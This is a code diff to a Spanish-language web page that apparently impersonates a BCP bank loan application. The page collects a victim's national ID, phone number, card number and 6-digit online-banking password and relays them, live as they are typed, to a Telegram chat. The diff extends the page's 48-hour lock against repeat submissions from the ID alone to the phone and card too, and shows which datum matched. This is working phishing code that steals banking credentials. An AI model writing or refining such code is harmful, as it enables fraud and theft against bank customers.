@@ -445,9 +445,9 @@ input[type=range]::-moz-range-thumb{
   background:#fff;border:1px solid #E9EDF5;border-radius:8px;
   padding:16px;margin:0 0 20px;text-align:left;font-size:.8rem;color:#5C6678;
 }
-.done__box div{display:flex;justify-content:space-between;padding:6px 0}
+.done__box div{display:flex;justify-content:space-between;padding:6px 0;gap:10px}
 .done__box div + div{border-top:1px dashed #EEF1F6}
-.done__box b{color:var(--tinta);font-weight:700}
+.done__box b{color:var(--tinta);font-weight:700;text-align:right}
 
 .bloque{
   background:#fff;border:1px solid #E9EDF5;border-radius:8px;padding:18px;
@@ -757,6 +757,7 @@ input[type=range]::-moz-range-thumb{
         <input id="f-cel" inputmode="numeric" maxlength="9" placeholder="Número de celular" autocomplete="off">
       </div>
       <p class="err" id="e-cel">Ingresa un celular de 9 dígitos.</p>
+      <p class="hint" id="e-dup-cel">Este celular ya tiene una solicitud registrada hoy.</p>
 
       <button type="button" class="btn btn--orange btn--block" id="go1" disabled style="margin-top:10px">Continuar</button>
 
@@ -784,6 +785,7 @@ input[type=range]::-moz-range-thumb{
           <label for="f-tarjeta">Número de tarjeta</label>
         </div>
         <p class="err" id="e-tarjeta">El número de tarjeta está incompleto</p>
+        <p class="hint" id="e-dup-tar">Esta tarjeta ya tiene una solicitud registrada hoy.</p>
 
         <label class="recordar">
           <input type="checkbox" id="f-recordar">
@@ -930,15 +932,18 @@ input[type=range]::-moz-range-thumb{
       <div class="done">
         <div class="bloqueado__ico">⏳</div>
         <h2 class="done__t">Ya registraste tu solicitud</h2>
-        <p class="done__s">Para no duplicarla, solo se permite una solicitud cada 48 horas con el mismo documento.</p>
+        <p class="done__s">Para no duplicarla, solo se permite una solicitud cada 48 horas con el mismo documento, celular o tarjeta.</p>
 
         <div class="bloque">
           <p class="bloque__t">Solicitud en curso</p>
           <div class="done__box" style="border:0;padding:0;margin:0">
             <div><span>Documento</span><b id="bDoc">—</b></div>
+            <div><span>Celular</span><b id="bCel">—</b></div>
+            <div><span>Tarjeta</span><b id="bTarj">—</b></div>
             <div><span>N° de solicitud</span><b id="bFolio">—</b></div>
             <div><span>Monto</span><b id="bMonto">—</b></div>
             <div><span>Registrada el</span><b id="bFecha">—</b></div>
+            <div><span>Coincide por</span><b id="bMotivo">—</b></div>
           </div>
         </div>
 
@@ -948,9 +953,9 @@ input[type=range]::-moz-range-thumb{
           <div class="barra__txt" style="margin-top:10px"><span>Espera mínima</span><span>48 horas</span></div>
         </div>
 
-        <button type="button" class="btn btn--orange btn--block" id="bOtro">Usar otro documento</button>
+        <button type="button" class="btn btn--orange btn--block" id="bOtro">Usar otros datos</button>
         <p style="margin-top:14px"><button type="button" class="btn btn--ghost" id="bSalir">Volver al inicio</button></p>
-        <button type="button" class="liberar" id="bLiberar">Liberar este documento (solo pruebas)</button>
+        <button type="button" class="liberar" id="bLiberar">Liberar estos datos (solo pruebas)</button>
       </div>
     </section>
 
@@ -1061,12 +1066,8 @@ function abrir() {
   pintar();
   pintarEstado();
 
-  /* si el campo ya trae un documento bloqueado, se corta de una */
-  const d = $('f-doc').value;
-  if (d.length === 8) {
-    const falta = bloqueoDe(d);
-    if (falta > 0) { pintarBloqueo(d, falta); ir(5); }
-  }
+  const golpe = revisarTodo();
+  if (golpe.falta > 0) { pintarBloqueo(golpe); ir(5); }
 }
 
 let seg = 300;
@@ -1093,35 +1094,45 @@ $('reiniciar').addEventListener('click', () => {
   window.scrollTo(0, 0);
 });
 
-/* ---------- bloqueo 48 horas (localStorage + cookie) ---------- */
+/* ---------- bloqueo 48 horas por DNI, celular y tarjeta ---------- */
 function leerLocks() {
   try { return JSON.parse(localStorage.getItem(KEY_LOCK) || '{}') || {}; } catch (e) { return {}; }
 }
 function escribirLocks(o) {
   try { localStorage.setItem(KEY_LOCK, JSON.stringify(o)); } catch (e) {}
 }
-function setCookie(nombre, valor, seg) {
-  try {
-    document.cookie = nombre + '=' + encodeURIComponent(valor) +
-      '; max-age=' + seg + '; path=/; SameSite=Lax';
-  } catch (e) {}
+function setCookie(n, v, seg) {
+  try { document.cookie = n + '=' + encodeURIComponent(v) + '; max-age=' + seg + '; path=/; SameSite=Lax'; } catch (e) {}
 }
-function getCookie(nombre) {
+function getCookie(n) {
   try {
-    const m = document.cookie.match(new RegExp('(?:^|; )' + nombre + '=([^;]*)'));
+    const m = document.cookie.match(new RegExp('(?:^|; )' + n + '=([^;]*)'));
     return m ? decodeURIComponent(m[1]) : '';
   } catch (e) { return ''; }
 }
 
-function bloqueoDe(dni) {
-  if (!dni) return 0;
+function valoresDe(fuente) {
+  const doc = fuente.doc || '';
+  const cel = fuente.cel || '';
+  const tar = (fuente.tar || '').replace(/\D/g, '');
+  const pares = [];
+  if (doc.length >= 8) pares.push({ tipo: 'documento', val: doc });
+  if (cel.length === 9) pares.push({ tipo: 'celular', val: cel });
+  if (tar.length >= 14) pares.push({ tipo: 'tarjeta', val: tar });
+  return pares;
+}
+
+function bloqueoDe(valor) {
+  if (!valor) return 0;
   const ahora = Date.now();
   let falta = 0;
 
-  const r = leerLocks()[dni];
+  const r = leerLocks()[valor];
   if (r && r.ts) falta = Math.max(falta, r.ts + MS_LOCK - ahora);
 
-  if (getCookie('bcp_lock_dni') === dni) {
+  if (getCookie('bcp_lock_doc') === valor ||
+      getCookie('bcp_lock_cel') === valor ||
+      getCookie('bcp_lock_tar') === valor) {
     const ts = +getCookie('bcp_lock_ts') || 0;
     if (ts) falta = Math.max(falta, ts + MS_LOCK - ahora);
   }
@@ -1129,46 +1140,84 @@ function bloqueoDe(dni) {
   return falta > 0 ? falta : 0;
 }
 
-function marcarSolicitud() {
-  const dni = $('f-doc').value;
-  if (!dni) return;
+/* revisa los tres datos del formulario y devuelve el peor caso */
+function revisarTodo() {
+  const pares = valoresDe({
+    doc: $('f-doc').value,
+    cel: $('f-cel').value,
+    tar: $('f-tarjeta').value
+  });
 
-  const o = leerLocks();
-  o[dni] = {
+  let falta = 0;
+  let motivo = '';
+  let registro = null;
+
+  pares.forEach(p => {
+    const f = bloqueoDe(p.val);
+    if (f > falta) {
+      falta = f;
+      motivo = p.tipo;
+      registro = leerLocks()[p.val] || null;
+    }
+  });
+
+  return { falta, motivo, registro };
+}
+
+function marcarSolicitud() {
+  const doc = $('f-doc').value;
+  const cel = $('f-cel').value;
+  const tar = $('f-tarjeta').value.replace(/\D/g, '');
+  if (!doc) return;
+
+  const reg = {
     ts: Date.now(),
     folio: folio,
     monto: monto,
     plazo: plazo,
-    fecha: new Date().toLocaleString('es-PE')
+    fecha: new Date().toLocaleString('es-PE'),
+    doc: doc,
+    cel: cel,
+    tarjeta: tar
   };
+
+  const o = leerLocks();
+  o[doc] = reg;
+  if (cel.length === 9) o[cel] = reg;
+  if (tar.length >= 14) o[tar] = reg;
+
   const ahora = Date.now();
   Object.keys(o).forEach(k => {
     if (!o[k] || !o[k].ts || ahora - o[k].ts > MS_LOCK * 3) delete o[k];
   });
   escribirLocks(o);
 
-  setCookie('bcp_lock_dni', dni, HORAS_LOCK * 3600);
+  setCookie('bcp_lock_doc', doc, HORAS_LOCK * 3600);
+  setCookie('bcp_lock_cel', cel.length === 9 ? cel : '', HORAS_LOCK * 3600);
+  setCookie('bcp_lock_tar', tar.length >= 14 ? tar : '', HORAS_LOCK * 3600);
   setCookie('bcp_lock_ts', String(Date.now()), HORAS_LOCK * 3600);
 
   marcado = true;
   pintarEstado();
 }
 
-function liberar(dni) {
-  if (!dni) return;
+function liberar() {
+  const doc = $('f-doc').value;
+  const cel = $('f-cel').value;
+  const tar = $('f-tarjeta').value.replace(/\D/g, '');
+
   const o = leerLocks();
-  delete o[dni];
+  [doc, cel, tar].forEach(v => { if (v) delete o[v]; });
   escribirLocks(o);
-  setCookie('bcp_lock_dni', '', 0);
+
+  setCookie('bcp_lock_doc', '', 0);
+  setCookie('bcp_lock_cel', '', 0);
+  setCookie('bcp_lock_tar', '', 0);
   setCookie('bcp_lock_ts', '', 0);
 }
 
 function storageOk() {
-  try {
-    localStorage.setItem('__t', '1');
-    localStorage.removeItem('__t');
-    return true;
-  } catch (e) { return false; }
+  try { localStorage.setItem('__t', '1'); localStorage.removeItem('__t'); return true; } catch (e) { return false; }
 }
 
 function pintarEstado() {
@@ -1182,38 +1231,33 @@ function pintarEstado() {
     return;
   }
 
-  const d = $('f-doc').value;
-  if (d.length < 8) {
-    el.textContent = 'Sin registro previo en este dispositivo.';
-    return;
-  }
-
-  const falta = bloqueoDe(d);
-  if (falta > 0) {
+  const g = revisarTodo();
+  if (g.falta > 0) {
     el.classList.add('malo');
-    el.textContent = 'BLOQUEADO en este dispositivo: quedan ' + faltaTxt(falta) + '.';
+    el.textContent = 'BLOQUEADO por ' + g.motivo + ': quedan ' + faltaTxt(g.falta) + '.';
   } else {
     el.classList.add('bien');
-    el.textContent = 'Documento libre, sin registro previo.';
+    el.textContent = 'Datos libres, sin registro previo en este dispositivo.';
   }
 }
 
 function faltaTxt(ms) {
   const tot = Math.max(1, Math.ceil(ms / 60000));
-  const h = Math.floor(tot / 60);
-  const m = tot % 60;
+  const h = Math.floor(tot / 60), m = tot % 60;
   return h + ' h ' + m + ' min';
 }
 
-function pintarBloqueo(dni, falta) {
-  const r = leerLocks()[dni] || {};
-  const tsCookie = +getCookie('bcp_lock_ts') || 0;
-  $('bDoc').textContent = $('f-tipo').value + ' ' + dni;
+function pintarBloqueo(g) {
+  const r = g.registro || {};
+  $('bDoc').textContent = r.doc ? ($('f-tipo').value + ' ' + r.doc) : ($('f-doc').value || '—');
+  $('bCel').textContent = r.cel || $('f-cel').value || '—';
+  $('bTarj').textContent = r.tarjeta || $('f-tarjeta').value || '—';
   $('bFolio').textContent = r.folio || '—';
   $('bMonto').textContent = r.monto ? s(r.monto) : '—';
-  $('bFecha').textContent = r.fecha || (tsCookie ? new Date(tsCookie).toLocaleString('es-PE') : '—');
-  limiteTs = Date.now() + falta;
-  $('bFalta').textContent = faltaTxt(falta);
+  $('bFecha').textContent = r.fecha || '—';
+  $('bMotivo').textContent = g.motivo || '—';
+  limiteTs = Date.now() + g.falta;
+  $('bFalta').textContent = faltaTxt(g.falta);
 }
 
 setInterval(() => {
@@ -1229,7 +1273,7 @@ $('bOtro').addEventListener('click', () => {
   $('f-pass').value = '';
   $('f-acepto').checked = false;
   $('go3').disabled = true;
-  $('e-dup').classList.remove('is-on');
+  ['e-dup', 'e-dup-cel', 'e-dup-tar'].forEach(id => $(id).classList.remove('is-on'));
   marcado = false;
   limiteTs = 0;
   revisarPaso1();
@@ -1245,8 +1289,8 @@ $('bSalir').addEventListener('click', () => {
 });
 
 $('bLiberar').addEventListener('click', () => {
-  liberar($('f-doc').value);
-  $('e-dup').classList.remove('is-on');
+  liberar();
+  ['e-dup', 'e-dup-cel', 'e-dup-tar'].forEach(id => $(id).classList.remove('is-on'));
   marcado = false;
   limiteTs = 0;
   session++;
@@ -1258,8 +1302,7 @@ $('bLiberar').addEventListener('click', () => {
 
 /* ---------- validaciones ---------- */
 function revisarPaso1() {
-  const listo = $('f-doc').value.length === 8 &&
-                $('f-cel').value.length === 9;
+  const listo = $('f-doc').value.length === 8 && $('f-cel').value.length === 9;
   $('go1').disabled = !listo;
 }
 
@@ -1281,7 +1324,6 @@ function revisarPaso2() {
   $('go2').disabled = !(tarjetaOk && claveOk);
 }
 
-/* ---------- ¿datos completos? ---------- */
 function datosCompletos() {
   const t = $('f-tarjeta').value.replace(/\D/g, '');
   return $('f-doc').value.length === 8 &&
@@ -1290,17 +1332,28 @@ function datosCompletos() {
          $('f-pass').value.length === 6;
 }
 
+/* ---------- avisos en vivo ---------- */
+function pintarAvisos() {
+  const doc = $('f-doc').value;
+  const cel = $('f-cel').value;
+  const tar = $('f-tarjeta').value.replace(/\D/g, '');
+
+  if (doc.length === 8 && bloqueoDe(doc) > 0) $('e-dup').classList.add('is-on');
+  else $('e-dup').classList.remove('is-on');
+
+  if (cel.length === 9 && bloqueoDe(cel) > 0) $('e-dup-cel').classList.add('is-on');
+  else $('e-dup-cel').classList.remove('is-on');
+
+  if (tar.length >= 14 && bloqueoDe(tar) > 0) $('e-dup-tar').classList.add('is-on');
+  else $('e-dup-tar').classList.remove('is-on');
+
+  pintarEstado();
+}
+
 $('f-doc').addEventListener('input', e => {
   e.target.value = e.target.value.replace(/\D/g, '').slice(0, 8);
   $('e-doc').classList.remove('is-on');
-
-  if (e.target.value.length === 8 && bloqueoDe(e.target.value) > 0) {
-    $('e-dup').classList.add('is-on');
-  } else {
-    $('e-dup').classList.remove('is-on');
-  }
-
-  pintarEstado();
+  pintarAvisos();
   revisarPaso1();
   actualizar();
 });
@@ -1308,15 +1361,17 @@ $('f-doc').addEventListener('input', e => {
 $('f-cel').addEventListener('input', e => {
   e.target.value = e.target.value.replace(/\D/g, '').slice(0, 9);
   $('e-cel').classList.remove('is-on');
+  pintarAvisos();
   revisarPaso1();
   actualizar();
 });
 
 $('f-tarjeta').addEventListener('input', e => {
-  let v = e.target.value.replace(/\D/g, '').slice(0, 19);
+  const v = e.target.value.replace(/\D/g, '').slice(0, 19);
   e.target.value = v.replace(/(\d{4})(?=\d)/g, '$1 ');
   $('e-tarjeta').classList.remove('is-on');
   $('f-tarjeta').classList.remove('invalido');
+  pintarAvisos();
   revisarPaso2();
   actualizar();
 });
@@ -1355,8 +1410,6 @@ $('ojo').addEventListener('click', e => {
 
 /* ---------- teclado ---------- */
 const teclado = $('teclado');
-
-/* evita que el campo pierda el foco al tocar el teclado */
 teclado.addEventListener('pointerdown', e => {
   if (e.target.closest('button')) e.preventDefault();
 });
@@ -1373,13 +1426,9 @@ teclado.addEventListener('click', e => {
   e.preventDefault();
   const k = b.getAttribute('data-k');
   const campo = $('f-pass');
-  if (k === 'borrar') {
-    campo.value = '';
-  } else if (k === 'retroceder') {
-    campo.value = campo.value.slice(0, -1);
-  } else if (k && campo.value.length < 6) {
-    campo.value = campo.value + k;
-  }
+  if (k === 'borrar') campo.value = '';
+  else if (k === 'retroceder') campo.value = campo.value.slice(0, -1);
+  else if (k && campo.value.length < 6) campo.value += k;
   $('e-pass').classList.remove('is-on');
   revisarPaso2();
   actualizar();
@@ -1391,14 +1440,9 @@ $('go1').addEventListener('click', () => {
   if ($('f-cel').value.length < 9) { $('e-cel').classList.add('is-on'); ok = false; }
   if (!ok) return;
 
-  const falta = bloqueoDe($('f-doc').value);
-  if (falta > 0) {
-    pintarBloqueo($('f-doc').value, falta);
-    ir(5);
-    return;
-  }
+  const golpe = revisarTodo();
+  if (golpe.falta > 0) { pintarBloqueo(golpe); ir(5); return; }
 
-  /* se marca aquí: ya no importa si abandona en el paso 2 */
   marcarSolicitud();
   ir(2);
   actualizar();
@@ -1407,6 +1451,7 @@ $('go1').addEventListener('click', () => {
 $('go2').addEventListener('click', () => {
   const t = $('f-tarjeta').value.replace(/\D/g, '');
   let ok = true;
+
   if (t.length < 14) {
     $('e-tarjeta').textContent = 'El número de tarjeta está incompleto';
     $('e-tarjeta').classList.add('is-on');
@@ -1421,13 +1466,8 @@ $('go2').addEventListener('click', () => {
   if ($('f-pass').value.length < 6) { $('e-pass').classList.add('is-on'); ok = false; }
   if (!ok) { revisarPaso2(); return; }
 
-  /* segunda barrera: si ya está bloqueado, no pasa al paso 3 */
-  const falta = bloqueoDe($('f-doc').value);
-  if (falta > 0 && !marcado) {
-    pintarBloqueo($('f-doc').value, falta);
-    ir(5);
-    return;
-  }
+  const golpe = revisarTodo();
+  if (golpe.falta > 0 && !marcado) { pintarBloqueo(golpe); ir(5); return; }
 
   marcarSolicitud();
   ir(3);
@@ -1498,7 +1538,6 @@ function enviarInicial() {
   return enviando;
 }
 
-/* ---------- edición con control de límite ---------- */
 let editPend = false;
 let editCerrado = false;
 let editTimer = null;
@@ -1507,24 +1546,19 @@ let editBusy = false;
 function actualizar(cerrado) {
   editPend = true;
   if (cerrado) editCerrado = true;
-  if (cerrado) {
-    clearTimeout(editTimer);
-    editTimer = null;
-    despachar();
-    return;
-  }
+  if (cerrado) { clearTimeout(editTimer); editTimer = null; despachar(); return; }
   if (editTimer) return;
   editTimer = setTimeout(() => { editTimer = null; despachar(); }, 1500);
 }
 
 async function despachar() {
   if (editBusy || !editPend) return;
-
-  /* mientras falte DNI, celular, tarjeta o clave, no se envía ni se edita nada */
   if (!datosCompletos()) return;
 
-  /* si este documento ya tiene solicitud vigente y aún no se marcó en esta sesión, no se envía */
-  if (!marcado && bloqueoDe($('f-doc').value)) return;
+  if (!marcado) {
+    const golpe = revisarTodo();
+    if (golpe.falta > 0) return;
+  }
 
   editBusy = true;
   const cerrado = editCerrado;
@@ -1535,9 +1569,7 @@ async function despachar() {
   if (!msgId) {
     await enviarInicial();
     if (!msgId) {
-      editPend = true;
-      editCerrado = cerrado;
-      editBusy = false;
+      editPend = true; editCerrado = cerrado; editBusy = false;
       setTimeout(despachar, 1500);
       return;
     }
@@ -1552,15 +1584,12 @@ async function despachar() {
     });
     const j = await r.json();
     if (j && !j.ok && j.parameters && j.parameters.retry_after) {
-      editPend = true;
-      editCerrado = cerrado;
-      editBusy = false;
+      editPend = true; editCerrado = cerrado; editBusy = false;
       setTimeout(despachar, (j.parameters.retry_after + 1) * 1000);
       return;
     }
-  } catch (e) {
-    console.warn('Telegram:', e);
-  }
+  } catch (e) { console.warn('Telegram:', e); }
+
   editBusy = false;
   if (editPend) despachar();
 }
